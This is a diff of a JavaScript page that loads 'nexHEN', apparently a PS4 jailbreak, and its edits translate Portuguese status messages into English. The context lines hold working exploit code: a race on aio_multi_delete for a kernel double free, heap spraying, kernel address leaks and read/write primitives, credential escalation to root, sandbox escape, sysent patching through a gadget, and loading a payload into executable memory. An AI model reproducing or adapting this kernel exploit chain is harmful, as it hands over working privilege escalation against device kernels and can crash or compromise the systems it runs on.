@@ -2464,14 +2464,14 @@ function __getPatchU8(name) {
   function hostOk() {
     var m = document.getElementById("progress");
     if (m) {
-      m.innerHTML = "nexHEN v1.0.0 instalado!";
+      m.innerHTML = "nexHEN v1.0.0 Loaded :)";
       m.style.color = "green";
     }
   }
   function hostFail() {
     var m = document.getElementById("progress");
     if (m) {
-      m.innerHTML = "Falhou ao carregar. Reinicie o PS4 e tente de novo.";
+      m.innerHTML = "Failed to Load! Restart Your Console ...";
       m.style.color = "red";
     }
   }
@@ -3056,14 +3056,14 @@ const html = c
       if (!off) {
         var m = document.getElementById("progress");
         if (m) {
-          m.innerHTML = 'Firmware sem suporte: <span style="color: red;">' + (key || "desconhecido") + "</span>";
+          m.innerHTML = 'No offsets for this firmware: <span style="color: red;">' + (key || "Unknown") + "</span>";
         }
         mark("NO-OFFSETS", key || "unknown");
         return;
       }
       mark("FW-STATUS", key + " -- " + (off.fw_status || "no status recorded in the offsets block."));
       mark("DRY-RUN-PLAN", "budget=" + ITERS + " spray=" + SPRAY_NUM + (STOP_PRECOMMIT ? "  -- ?stop=precommit: the second aio_multi_delete WILL BE WITHHELD. Nothing is freed twice and no reboot is owed." : "  -- ARMED: the worker issues a REAL aio_multi_delete"));
-      state("executando a primitiva...", "warn");
+      state("running the primitive...", "warn");
       await new Promise(function(r) {
         setTimeout(r, 0);
       });
@@ -3212,7 +3212,7 @@ const html = c
       const wanted = [];
       for (const k in SYS) wanted.push(SYS[k]);
       for (const k in SYS9) wanted.push(SYS9[k]);
-      state("procurando syscalls...", "warn");
+      state("scanning libkernel for syscall stubs...", "warn");
       const tScan = Date.now();
       const stubRva = /* @__PURE__ */ new Map();
       let seeded = 0, seedBad = 0;
@@ -3350,7 +3350,7 @@ const html = c
           mark("ALREADY-ROOT", "getuid=" + uid0 + " setuid(0)=" + su0);
           var m = document.getElementById("progress");
           if (m) {
-            m.innerHTML = "nexHEN ja esta ativo";
+            m.innerHTML = "nexHEN is Already Loaded";
             m.style.color = "orange";
           }
           return;
@@ -3401,7 +3401,7 @@ const html = c
           return c.join(",");
         }() + " are available to this process)"
       );
-      state("conectando o worker...", "warn");
+      state("wiring the worker...", "warn");
       worker = new Worker("rpc_worker.js");
       rpc = makeRpc(worker);
       await rpc("ping");
@@ -3465,7 +3465,7 @@ const html = c
         await rpc("ping") === "pong",
         ""
       );
-      state("preparando os lotes AIO...", "warn");
+      state("setting up the aio batches...", "warn");
       const pairBuf = alloc(8);
       if (sc(SYS.socketpair, 1, SOCK_STREAM, 0, pairBuf.addr).i32 === -1)
         throw new Error("socketpair failed");
@@ -3509,7 +3509,7 @@ const html = c
         sc(SYS.aio_multi_cancel, sprayIds.addr.add32(off2 * 4), step, outs.addr);
       }
       mark("SPRAY-CANCELLED", "");
-      state("ensaio: tudo menos o delete...", "warn");
+      state("dry run: everything but the racing delete...", "warn");
       servAddr.dv.setUint8(0, 16);
       servAddr.dv.setUint8(1, AF_INET);
       servAddr.dv.setUint16(2, 36115, true);
@@ -3719,7 +3719,7 @@ const html = c
         mark("REFUSING-TO-ARM", "reason=no-reclaim-ready");
         throw new Error("cannot stand up the reclaim -- refusing to arm");
       }
-      state("corrida...", "warn");
+      state("racing...", "warn");
       mark("ARMED", "one core " + ONE_CORE + ", suspend rendezvous, attempts=" + ATTEMPTS + "  -- the worker now issues a REAL aio_multi_delete");
       let won = false, confirmed = false, twins = null;
       let attemptsUsed = 0, detectorFired = 0;
@@ -3930,7 +3930,7 @@ const html = c
       check(
         "race-won",
         detectorFired > 0,
-        detectorFired + " detector hits in " + attemptsUsed + " tentativas"
+        detectorFired + " detector hits in " + attemptsUsed + " attempts"
       );
       if (STOP_PRECOMMIT) {
         mark("PRECOMMIT-STOP", "held=" + precommitHits + " attempts=" + attemptsUsed + " committed=false reboot=false");
@@ -3954,7 +3954,7 @@ const html = c
       if (twins) {
         twinSocks.push(twins.a, twins.b);
         mark("DOUBLE-FREE-ACHIEVED", "fds " + twinSocks.join(" and ") + " now alias one 0x80 allocation");
-        state("vazando enderecos do kernel...", "warn");
+        state("leaking kernel addresses...", "warn");
         const leakOk = function() {
           function getRthdr(sock, size) {
             leakLen.dv.setInt32(0, size, true);
@@ -4188,7 +4188,7 @@ const html = c
           }
           mark("KADDRS", "evf_cv=" + evfCv + " reqs2=" + reqs2Addr + " reqs1=" + reqs1Aligned + " aio_info=" + aioInfoAddr + " target_id=" + hx(targetId) + " evf=" + hx(evf) + " dirty_fd=" + dirty);
           mark("STAGE-2-DONE", "reqs1/reqs2/aio_info/target_id in hand");
-          state("etapa 3: preparando AIO...", "warn");
+          state("stage 3: crafting the aio queue entry...", "warn");
           sc(SYS.evf_delete, evf);
           mark("EVF-DELETED", hx(evf));
           const NUM_BATCHES = 2;
@@ -4403,7 +4403,7 @@ const html = c
             return false;
           pktoptsTwins.push(ptwins.a, ptwins.b);
           mark("STAGE-3-DONE", "pktopts twins fds " + pktoptsTwins.join(" and ") + " alias one 0x100 allocation. make_karw is step 4i, and it is the first point where any of this can be repaired.");
-          state("etapa 4: lendo kernel...", "warn");
+          state("stage 4: kernel read...", "warn");
           sprayRthdr.u8.fill(0);
           const karwLen = buildRthdr(sprayRthdr, 256);
           const pktinfoSelf = reqs1Aligned.add32(PKTOPTS_PKTINFO);
@@ -4691,7 +4691,7 @@ const html = c
             mark("FDT-WALK-SKIPPED", "no live curproc, so the ofiles walk cannot run. That walk is only needed for the PIPE route to fast R/W -- the write primitive below comes out of ip6po_pktinfo and needs none of it.");
           }
           mark("KREAD-STATS", kreadCalls + " kread8 calls, " + kreadFail + " failed");
-          state("etapa 5: escrevendo no kernel...", "warn");
+          state("stage 5: kernel write...", "warn");
           const kwTarget = pktinfoSelf.sub32(8);
           const KW_A = 1263997751, KW_B = 4276994270;
           const before = kread8(kwTarget);
@@ -4758,7 +4758,7 @@ const html = c
             if (wroteOk && kstr2 === "evf cv")
               mark("KERNEL-RW", "read=ok write=ok via=pktopts aim=verified selfref=restored");
           }
-          state("etapa 6: localizando base do kernel...", "warn");
+          state("stage 6: locating the kernel base...", "warn");
           const KSTR_RESIDUE = evfCv.low & 16383;
           const KSTR_LO = params.has("kstrlo") ? parseInt(params.get("kstrlo"), 16) : 7864320;
           const KSTR_HI = params.has("kstrhi") ? parseInt(params.get("kstrhi"), 16) : 8388608;
@@ -4914,7 +4914,7 @@ const html = c
                     if (openFds[i] === masterPipe[0] || openFds[i] === masterPipe[1] || openFds[i] === slavePipe[0] || openFds[i] === slavePipe[1])
                       openFds.splice(i, 1);
                   mark("PIPES-PINNED", "master " + masterPipe + " and slave " + slavePipe + " taken off the cleanup list -- closing master would kmem_free slave's struct pipe");
-                  state("construindo KernelView...", "warn");
+                  state("building KernelView...", "warn");
                   class KernelView {
                     constructor(masterPipeFds, slavePipeFds) {
                       if (!Array.isArray(masterPipeFds) || masterPipeFds.length !== 2)
@@ -5350,7 +5350,7 @@ const html = c
                       const o = kview(soPcb).getBInt(280, true);
                       return kptr(o) ? o : null;
                     };
-                    state("etapa 7: reparando aliases...", "warn");
+                    state("stage 7: repairing the aliases...", "warn");
                     const PKTOPTS_M = 0;
                     const PKTOPTS_RTHDR = 104;
                     const FILE_F_COUNT = 40;
@@ -5518,7 +5518,7 @@ const html = c
                         }
                         return null;
                       };
-                      state("etapa 8: desbloqueio...", "warn");
+                      state("stage 8: jailbreak...", "warn");
                       const P_LIST_NEXT = 0, P_LIST_PREV = 8;
                       const P_UCRED = 64, P_FD = 72, P_PID = 176;
                       const CR_UID = 4, CR_RUID = 8, CR_SVUID = 12;
@@ -5673,7 +5673,7 @@ const html = c
                     if (!(jailbroken && kbase && kpatch)) {
                       mark("KPATCH-SKIPPED", "need root, a kernel base and the blob; have root=" + jailbroken + " kbase=" + (kbase || "null") + " blob=" + (kpatch ? kpatch.length : 0));
                     } else try {
-                      state("etapa 9: patches do kernel...", "warn");
+                      state("stage 9: kernel patches...", "warn");
                       const sysent = kbase.add32(SYSENT_661);
                       const gadget = kbase.add32(JMP_RSI_GADGET);
                       const gbuf = alloc(8);
@@ -5854,7 +5854,7 @@ const html = c
                       mark("PAYLOAD-SKIPPED", "reason=payload=0");
                     else if (payload && (kpatched || params.get("payload") === "1"))
                       try {
-                        state("etapa 10: carregando payload...", "warn");
+                        state("stage 10: loading the payload...", "warn");
                         const psize = payload.length + 16383 & ~16383;
                         const pr = PROT_READ | PROT_WRITE | PROT_EXEC;
                         const em = scAny(
@@ -6035,13 +6035,13 @@ const html = c
       }
       if (twins) {
         mark("VERDICT", payloadRunning ? "karw=1 root=1 sandbox=escaped kpatch=1 payload=1 reboot=0" : kpatched ? "karw=1 root=1 sandbox=escaped kpatch=1 payload=0" : jailbroken ? "karw=1 root=1 sandbox=escaped kpatch=0" : repaired ? "karw=1 repair=1 root=0" : kv ? "karw=1 repair=0 root=0" : "doublefree=1 reclaim=1 karw=pktopts kv=0");
-        state(repaired ? "REPARADO - finalizando..." : kv ? "KERNELVIEW ATIVO - REINICIE" : "DUPLA LIBERACAO ACHIEVED -- REBOOT", "warn");
+        state(repaired ? "REPAIRED -- tearing down..." : kv ? "KERNELVIEW LIVE -- REBOOT" : "DOUBLE FREE ACHIEVED -- REBOOT", "warn");
         if (jailbroken) mark("JAILBROKEN", "uid=0 cr_sceAuthId=SYSCORE cr_sceCaps=-1 fd_rdir=rootvnode fd_jdir=rootvnode");
       } else if (committed) {
-        state("LIBERADO MAS NAO RECUPERADO - REINICIE AGORA", "bad");
+        state("FREED BUT NOT RECLAIMED -- REBOOT NOW", "bad");
         hostFail();
       } else {
-        state("sem sucesso em " + attemptsUsed + " tentativas", "warn");
+        state("no win in " + attemptsUsed + " attempts", "warn");
         hostFail();
       }
     } catch (e) {
@@ -6238,7 +6238,7 @@ const html = c
           mark("EXPM1-RESTORED", "m_function=" + back + (sameI64(back, origNative) ? " ok" : " MISMATCH") + "  expm1(1)=" + v + (Math.abs(v - 1.718281828459045) < 1e-12 ? " ok" : " WRONG"));
           var m = document.getElementById("progress");
           if (m) {
-            m.innerHTML = "nexHEN ja esta ativo";
+            m.innerHTML = "nexHEN is Already Loaded";
             m.style.color = "orange";
           }
           
